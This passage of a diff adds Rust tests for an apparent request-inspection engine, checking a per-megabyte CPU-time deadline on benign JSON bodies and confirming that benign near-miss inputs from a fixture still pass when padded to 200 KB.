+            Lane2Clock::from_fn(move || base + Self::read(&wall.wall_now, &wall.wall_pending)),
+            Lane1CpuClock::from_fn(move || Self::read(&cpu.cpu_now, &cpu.cpu_pending)),
+        )
+    }
+}
+
+/// A 1 MiB benign JSON body whose every window costs `cost` of Lane 1 time,
+/// on the shipped deadline with `patch`: where it is refused, if it is.
+async fn refused_at(patch: &serde_json::Value, cost: Duration) -> Result<Option<At>, AnyError> {
+    let armed = Arc::new(Armed::default());
+    let (wall, cpu) = armed.clocks();
+    let engine = engine_on(patch, wall, cpu)?;
+    let req = Req::new("application/json", benign_json(DATA_LIMIT), Length::Declared);
+    let walk = walk_armed(&engine, &host(false), &req, |window| {
+        armed.arm(if window.is_some() { cost } else { Duration::ZERO });
+    })
+    .await;
+    println!("1 MiB JSON at {cost:?} per window, {patch}: {}", walk.describe());
+    if let Some(block) = walk.block() {
+        assert_eq!(
+            rule_id(&block.decision),
+            Some("LANE1-002"),
+            "{}",
+            describe(&block.decision)
+        );
+    }
+    Ok(walk.block().map(|step| step.at))
+}
+
+/// 50 ms plus 240 ms per MiB is 15 ms per 64 KiB window: 14 ms windows are
+/// never refused over 1 MiB; 20 ms windows are refused once the request's
+/// time reaches 50 + 15 ms per window, at the tenth window (index 9: 10 x 20
+/// = 200 = 50 + 10 x 15). With no allowance the third window is refused
+/// (3 x 20 >= 50).
+#[tokio::test]
+async fn the_deadline_grows_with_the_admitted_bytes() -> TestResult {
+    let shipped = serde_json::json!({});
+    assert_eq!(refused_at(&shipped, Duration::from_millis(14)).await?, None);
+    assert_eq!(
+        refused_at(&shipped, Duration::from_millis(20)).await?,
+        Some(At::Window(9, 9 * WINDOW - OVERLAP))
+    );
+    let absolute = serde_json::json!({"lane1": {"deadline_ms_per_mib": 0}});
+    assert_eq!(
+        refused_at(&absolute, Duration::from_millis(20)).await?,
+        Some(At::Window(2, 2 * WINDOW - OVERLAP))
+    );
+    Ok(())
+}
+
+// ─── 9. Benign near misses, padded ───────────────────────────────────────────
+
+const BENIGN_NEAR_MISSES: &str = include_str!("fixtures/lane1/benign_near_misses.tsv");
+
+/// The value of a double-quoted fixture literal (`\n`, `\r`, `\t`, `\"`,
+/// `\'`, `\\` and `\u{…}`).
+fn unescape(literal: &str) -> Option<String> {
+    let inner = literal.strip_prefix('"')?.strip_suffix('"')?;
+    let mut out = String::with_capacity(inner.len());
+    let mut chars = inner.chars();
+    while let Some(c) = chars.next() {
+        if c != '\\' {
+            out.push(c);
+            continue;
+        }
+        out.push(match chars.next()? {
+            'n' => '\n',
+            'r' => '\r',
+            't' => '\t',
+            e @ ('"' | '\'' | '\\') => e,
+            'u' => {
+                if chars.next()? != '{' {
+                    return None;
+                }
+                let hex: String = chars.by_ref().take_while(|c| *c != '}').collect();
+                char::from_u32(u32::from_str_radix(&hex, 16).ok()?)?
+            }
+            _ => return None,
+        });
+    }
+    Some(out)
+}
+
+/// The fixture's `text/plain` `pass` rows, padded to 200 KB, keep the verdict
+/// they have in a one-window body: a pass.
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn benign_near_misses_pass_padded_to_200_kb() -> TestResult {
+    let engine = shipped_engine()?;
+    let host = host(false);
+    let mut wrong = Vec::new();
+    let mut rows = 0;
+    for (line, text) in BENIGN_NEAR_MISSES.lines().enumerate() {
+        let mut fields = text.split('\t');
+        let (Some("text/plain"), Some("pass"), Some(literal)) = (fields.next(), fields.next(), fields.next()) else {
+            continue;
+        };
+        let row = unescape(literal).ok_or_else(|| format!("line {}: {literal}", line + 1))?;
+        rows += 1;
+        let small = walk(
+            &engine,
+            &host,
+            &Req::new("text/plain", format!("pad\n{row}").into_bytes(), Length::Declared),
+        )
+        .await;
+        let padded = format!("pad {}\n{row}", "A".repeat(200_000));
+        let large = walk(
+            &engine,
+            &host,
+            &Req::new("text/plain", padded.into_bytes(), Length::Declared),
+        )
+        .await;
+        println!(
+            "near miss {}: small {}, 200 KB {}",
+            line + 1,
+            small.describe(),
+            large.describe()
+        );
+        if small.blocked() || large.blocked() {
+            wrong.push(format!(
+                "line {}: {row:?}: small {}, 200 KB {}",
+                line + 1,
+                small.describe(),
+                large.describe()
+            ));
+        }
+    }
+    assert!(rows > 100, "the fixture's rows were read: {rows}");
+    assert!(wrong.is_empty(), "benign rows refused: {wrong:#?}");
+    Ok(())
+}
